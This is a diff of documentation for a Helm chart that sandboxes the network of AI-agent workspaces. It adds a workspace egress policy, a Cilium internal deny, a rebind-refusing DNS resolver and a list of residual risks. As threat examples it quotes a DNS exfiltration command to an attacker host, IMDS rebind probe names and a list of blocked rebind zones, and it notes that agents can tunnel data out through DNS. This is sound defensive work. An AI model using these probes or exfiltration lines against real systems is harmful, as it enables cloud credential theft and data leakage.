@@ -234,7 +234,7 @@ networkPolicy:
 
 This list mirrors `privateOrInternalCIDRs` in [`controller/internal/workspace/network_policy.go`](https://github.com/lenaxia/LLMSafeSpaces/blob/main/controller/internal/workspace/network_policy.go). Keep both in sync; the chart test `TestG16_DefaultRender_BlockedEgressIncludesAllControllerSideCIDRs` pins parity.
 
-**DNS** is explicitly allowed to the kube-dns service:
+**DNS** is allowed only to the workspace DNS resolver (see [Workspace network sandbox](#workspace-network-sandbox)); the internet rule covers every port except 53 and 853, so a workspace cannot query kube-dns or a public resolver directly. With `workspaceDNS.enabled=false` the DNS rule targets kube-dns instead:
 
 ```yaml
 networkPolicy:
@@ -243,10 +243,74 @@ networkPolicy:
     k8s-app: kube-dns
 ```
 
-Override on clusters with non-standard DNS.
+!!! danger "Disabling the workspace egress NetworkPolicy"
+    Kubernetes NetworkPolicy **unions** allow rules across all policies attached to a pod, so this NP (internet minus internal ranges) widens a stricter CNP allowlist. Setting `networkPolicy.workspaceEgress.enabled=false` is still supported, but **the render fails** unless a replacement is in place: either `networkPolicy.cilium.enabled=true` (the chart then always renders the non-widening internal deny) or the replacement is declared in `networkPolicy.workspaceEgress.externalPolicies`. The controller refuses to create workspace pods while any declared policy is missing. This closes the 2026-12 incident class: prod disabled this NP in favor of a CNP that had since been deleted, and workspaces ran with no egress policy.
 
-!!! danger "Why the workspaceEgress toggle exists"
-    Kubernetes NetworkPolicy **unions** allow rules across ALL policies attached to a pod. If both this chart's NP AND a Cilium `CiliumNetworkPolicy` are in play, effective egress = union = whichever is more permissive. Since this NP allows `0.0.0.0/0` by default, it defeats FQDN-based allowlists in the CNP. Set `networkPolicy.workspaceEgress=false` **only** when a CNI-native policy (Cilium CNP, Calico GlobalNetworkPolicy) is enforcing a strict FQDN allowlist — otherwise workspace pods have no egress restriction at all.
+---
+
+## Workspace network sandbox
+
+Added after the 2026-12 GuardDuty findings (workspace pods looked up `169.254.169.254.nip.io`, an IMDS DNS-rebind probe). **Workspace internet egress stays unfiltered by design**; the sandbox closes internal ranges only.
+
+| Layer | Where | What it does |
+|---|---|---|
+| Egress NetworkPolicy | `workspace-network-policy.yaml` | Allow-list: DNS to the workspace resolver; the platform endpoints below; `0.0.0.0/0` and `::/0` minus every internal range, on every port except 53/853. |
+| Cilium internal deny | `workspace-sandbox-cilium.yaml` (`networkPolicy.cilium.enabled`) | `egressDeny` rules, which win over **every** allow from any policy: `host`, `remote-node`, `kube-apiserver`, `health` and `unmanaged` entities; the internal CIDRs; every pod outside the platform endpoints; DNS to the world. `enableDefaultDeny` is off, so on its own it never blocks the internet. Rendered even with the NP disabled. |
+| Workspace DNS resolver | `workspace-dns.yaml` (`workspaceDNS.enabled`, default on) | A dedicated CoreDNS only workspace pods use (the controller sets `dnsPolicy: None` with its ClusterIP). It answers REFUSED for DNS-rebind names before they leave the cluster. |
+| Controller gate | `--required-sandbox-policies` | No workspace pod is created until every sandbox policy and the resolver Service exist in the workspace namespace. A missing one holds the workspace in Creating with a `PodBuildFailed` condition naming it, re-checked every 30 s. |
+
+**Denied ranges**: `169.254.0.0/16` (IMDS and link-local), `fc00::/7` (includes the IPv6 IMDS `fd00:ec2::254`), `fe80::/10`, RFC1918, CGNAT `100.64.0.0/10`, loopback, multicast, `0.0.0.0/8`, and `networkPolicy.clusterCIDRs` (`vpc`, `node`, `pod`, `service`, `kubeAPIServer`). With `networkPolicy.profile: production` the render fails if any of `vpc`, `node`, `pod` or `service` is empty.
+
+**Required platform endpoints** (the only in-cluster destinations a workspace reaches):
+
+| Endpoint | Selector, port | Used for |
+|---|---|---|
+| Workspace DNS resolver | release ns, `app.kubernetes.io/component=workspace-dns`, UDP/TCP 53 | all name resolution |
+| Platform API (`<release>-api`) | release ns, `networkPolicy.apiPodLabelSelector`, TCP `api.service.port` (8080) | pod bootstrap and resync-secrets, the agentd relay WebSocket, board/MCP tools |
+| Inference relay router | release ns, `app.kubernetes.io/component=relay-router`, TCP 8080 | only with `controller.inferenceRelay.enabled` or `allowRelayRouterEgress` |
+| llm-relay router | `relayOnlyKeyDelivery.namespace`, `app.kubernetes.io/name=llm-relay-router`, TCP 8090 | only with `relayOnlyKeyDelivery.enabled` |
+| Operator grants (e.g. kubernetes-mcp) | a separate NetworkPolicy, plus the namespace in `networkPolicy.cilium.internalDeny.allowedNamespaces` | per-user grants |
+
+Everything public (LLM providers, registries, git hosts, the public API origin `api.<domain>`) goes over the internet rule. The workspace event bus (`controller.workspaceEventbusAddr`) has no workspace egress rule today; it is not used in production.
+
+**DNS-rebind refusal.** The resolver refuses, with REFUSED:
+
+- in every zone, names with a private, link-local or CGNAT IPv4 address written in them, dotted or dashed (`169.254.169.254.nip.io`, `x-10-0-0-1.example.com`);
+- inside the wildcard-IP zones (`workspaceDNS.rebindZones`: nip.io, sslip.io, xip.io, traefik.me, local.gd, 1u.ms, rbndr.us, rebind.it, rebind.network), also the hex (`a9fea9fe.nip.io`) and IPv6 (`fd00-ec2--254.sslip.io`) spellings;
+- every name in `workspaceDNS.extraBlockedZones`.
+
+Loopback spellings (`127.0.0.1.nip.io`) still resolve: they reach only the pod itself. Public addresses via nip.io (`203-0-113-5.nip.io`) keep working.
+
+*Why a dedicated CoreDNS and not a Cilium DNS rule*: Cilium L7 DNS rules only allow-list names (no deny patterns), an L4 allow on port 53 from any other policy switches the L7 rule off, and `toFQDNs` is not supported in deny rules. The cluster CoreDNS is not chart-owned and cannot tell workspace pods from other pods (with ENI IPAM they share subnets). A resolver that only workspace pods use is scoped by construction.
+
+**Residual risk**
+
+- A name with no address in it whose record points at an internal address (attacker-controlled `rebind.attacker.com A 169.254.169.254`) still resolves: CoreDNS cannot filter answers. The connection is then dropped by the egress deny, which is the primary control. The lookup may still reach the VPC resolver and show up in GuardDuty.
+- DNS over HTTPS on 443 bypasses the resolver (it is internet traffic); the answers are still subject to the egress deny.
+- The EKS **public** API endpoint is an internet address and stays reachable. Workspace pods carry no Kubernetes API credential (no service-account token automount). Restrict it with the cluster's `publicAccessCidrs`.
+- ICMP to the internet is not allowed by the NetworkPolicy (its internet rule lists TCP/UDP port ranges so it can skip 53/853).
+- `legacyClusterDNSEgress: true` (the rollout lever for pods created before the resolver) lets a workspace query kube-dns directly and skip the rebind refusal. Turn it off once the workspaces have been recycled.
+- Without Cilium, the NetworkPolicy alone is the control: a widening allow policy from elsewhere is unioned with it.
+
+### Example (EKS + Cilium ENI mode)
+
+```yaml
+networkPolicy:
+  profile: production
+  clusterCIDRs:
+    vpc: ["10.42.0.0/16"]
+    node: ["10.42.0.0/16"]
+    pod: ["10.42.0.0/16"]      # ENI IPAM: pod IPs are VPC IPs
+    service: ["172.20.0.0/16"]
+  cilium:
+    enabled: true
+    internalDeny:
+      allowedNamespaces: [kubernetes-mcp]
+workspaceDNS:
+  legacyClusterDNSEgress: true   # first release only, then remove
+```
+
+The e2e `scripts/workspace-egress-sandbox-e2e.sh` (workflow `workspace-egress-sandbox-e2e.yml`) runs this on kind with Cilium and fails if a workspace pod reaches any internal target.
 
 ---
 
@@ -346,20 +410,18 @@ The default is `false` because the user-traffic source is deployment-specific (i
 
 ## IPv6 caveats
 
-!!! info "IPv6 egress is denied by default (G43 resolved)"
-    The workspace egress NetworkPolicy has `policyTypes: [Egress]`, which default-denies ALL egress not explicitly allowed. The `allowedEgressCIDRs: [0.0.0.0/0]` matches IPv4 only (Kubernetes `ipBlock` CIDRs are address-family-specific). IPv6 traffic is denied by omission — no egress rule matches `::/0`.
-
-    **If you need IPv6 egress** (e.g. your LLM provider is IPv6-only), add `::/0` (with appropriate exceptions for ULA/link-local) to `networkPolicy.allowedEgressCIDRs` in your Helm values. Without that, workspace pods are effectively IPv4-only for external connectivity.
+!!! info "IPv6 egress"
+    The `public` posture renders `::/0` next to `0.0.0.0/0`, minus `networkPolicy.blockedEgressCIDRsV6` (ULA `fc00::/7` — which includes the IPv6 IMDS `fd00:ec2::254` — link-local, loopback, multicast) and the IPv6 entries of `networkPolicy.clusterCIDRs`. On IPv4-only clusters this has no effect.
 
 ---
 
 ## DNS exfiltration
 
-DNS is allowed to kube-dns on port 53 (UDP/TCP). This is required for the workspace to resolve any external host on boot. The threat: an agent can encode exfiltrated data in DNS query names (e.g. `curl secret.attacker.com` or a DNS-tunneling client).
+DNS is allowed to the workspace DNS resolver on port 53 (UDP/TCP). This is required for the workspace to resolve any external host on boot. The threat: an agent can encode exfiltrated data in DNS query names (e.g. `curl secret.attacker.com` or a DNS-tunneling client).
 
 ### Current state
 
-- The chart's egress NP allows port 53 to kube-dns **and** `0.0.0.0/0` (minus RFC1918) — so external DNS resolvers (e.g. `8.8.8.8:53`) are also reachable (gap G30, accepted — standard NetworkPolicy cannot restrict DNS by domain). The two rules are OR-ed.
+- DNS goes only to the workspace resolver: the internet rule skips ports 53 and 853, and with Cilium the internal deny also denies DNS to the world (G30 closed for plain DNS; DNS over HTTPS on 443 remains possible).
 - There is no DNS query body inspection. This is accepted residual risk (G14): no code path inspects outbound HTTP request bodies either.
 
 ### Operator mitigations
